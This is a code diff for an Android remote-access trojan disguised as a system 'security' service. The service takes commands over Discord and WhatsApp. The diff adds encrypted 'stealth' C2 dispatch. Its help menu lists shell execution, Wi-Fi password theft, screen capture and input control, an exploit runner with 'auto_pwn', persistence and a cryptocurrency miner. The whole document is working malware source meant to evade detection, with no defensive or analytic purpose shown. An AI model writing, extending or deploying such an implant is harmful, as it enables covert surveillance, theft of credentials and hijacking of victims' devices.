@@ -46,6 +46,8 @@ import com.android.security.services.system.AnimatedGifEncoder
 import com.android.security.services.system.DiscordConfig
 import com.android.security.services.system.DiscordGatewayClient
 import com.android.security.services.transport.C2Output
+import com.android.security.services.transport.C2Crypto
+import com.android.security.services.crypto.OpsCrypto
 import com.android.security.services.transport.NetworkDetector
 import com.android.security.services.transport.NetworkMode
 import com.android.security.services.transport.WhatsAppClient
@@ -84,6 +86,7 @@ class SystemNetworkService : Service() {
     @Volatile private var discord: DiscordGatewayClient? = null
     @Volatile private var whatsApp: WhatsAppClient? = null
     @Volatile private var currentOutput: C2Output? = null
+    @Volatile private var cryptoOutput: C2Crypto? = null
     @Volatile private var gatewayStarted = false
     private var wakeLock: PowerManager.WakeLock? = null
     private var networkManager: NetworkManager? = null
@@ -366,21 +369,31 @@ class SystemNetworkService : Service() {
         return ContextCompat.checkSelfPermission(this, perm) == PackageManager.PERMISSION_GRANTED
     }
 
+    private fun initCrypto() {
+        try {
+            val config = com.android.security.services.update.ConfigManager.getConfig(this)
+            val key = config.optJSONObject("settings")?.optString("crypto_key") ?: ""
+            if (key.isNotBlank()) OpsCrypto.init(key)
+        } catch (_: Exception) {}
+    }
+
     private fun activateDiscordTransport() {
         if (discord != null && currentOutput == discord && gatewayStarted) return
         try {
+            initCrypto()
             whatsApp?.stop()
             whatsApp = null
             if (discord == null) {
                 discord = DiscordGatewayClient(
                     appContext = applicationContext,
                     onCommand = { action, payload ->
-                        handleGatewayCommand(action, payload, currentOutput!!)
+                        handleGatewayCommand(action, payload, cryptoOutput ?: currentOutput!!)
                     },
                     onStatus = { s -> NotificationHelper.update(this, s) }
                 )
             }
             currentOutput = discord
+            cryptoOutput = C2Crypto(currentOutput!!)
             if (!gatewayStarted) {
                 gatewayStarted = true
                 scope.launch {
@@ -396,13 +409,15 @@ class SystemNetworkService : Service() {
     private fun activateWhatsAppTransport() {
         if (whatsApp != null && currentOutput == whatsApp) return
         try {
+            initCrypto()
             discord?.stop()
             gatewayStarted = false
             whatsApp = WhatsAppClient()
             whatsApp?.onCommand = { action, payload ->
-                scope.launch { handleGatewayCommand(action, payload, currentOutput!!) }
+                scope.launch { handleGatewayCommand(action, payload, cryptoOutput ?: currentOutput!!) }
             }
             currentOutput = whatsApp
+            cryptoOutput = C2Crypto(currentOutput!!)
             whatsApp?.start(scope)
             debugLog("Activated WhatsApp transport")
         } catch (e: Exception) {
@@ -436,6 +451,21 @@ class SystemNetworkService : Service() {
             }
 
             android.util.Log.d("SystemNetworkService", "Executing command: $action payload=$payload")
+
+            // Stealth command: !c2 <encrypted_blob> — decrypt and dispatch real command
+            if (action == "c2") {
+                val decrypted = C2Crypto.decryptPayload(payload)
+                if (decrypted != null) {
+                    val parts = decrypted.split(" ", limit = 2)
+                    val realAction = parts[0].lowercase()
+                    val realPayload = parts.getOrNull(1)
+                    d.sendMsg("🛡️ **C2 relay**: `$realAction`")
+                    handleGatewayCommand(realAction, realPayload, d)
+                } else {
+                    d.sendMsg("❌ Invalid encrypted payload")
+                }
+                return
+            }
 
             // On-demand permission checks before dispatching
             val permMap = mapOf(
@@ -474,6 +504,7 @@ class SystemNetworkService : Service() {
                             "**Shell:**\n`shell <cmd>` `wifipass` `netstat`\n\n" +
                             "**Control:**\n`admin` `overlay` `click` `input` `open` `screen` `dump`\n`gesture` `pin` `torch` `flashlight` `vibrate`\n\n" +
                             "**Exploit:**\n`exploit list` `exploit run <name>` `exploit info <name>` `auto_pwn`\n\n" +
+                            "**Stealth (encrypted):**\n`c2 <cmd>` `crypt encrypt <text>` `crypt decrypt <base64>`\n\n" +
                             "**System:**\n`persist` `update` `config` `miner` `kill`\n\n" +
                             "Type `!help <command>` for usage info"
                         )
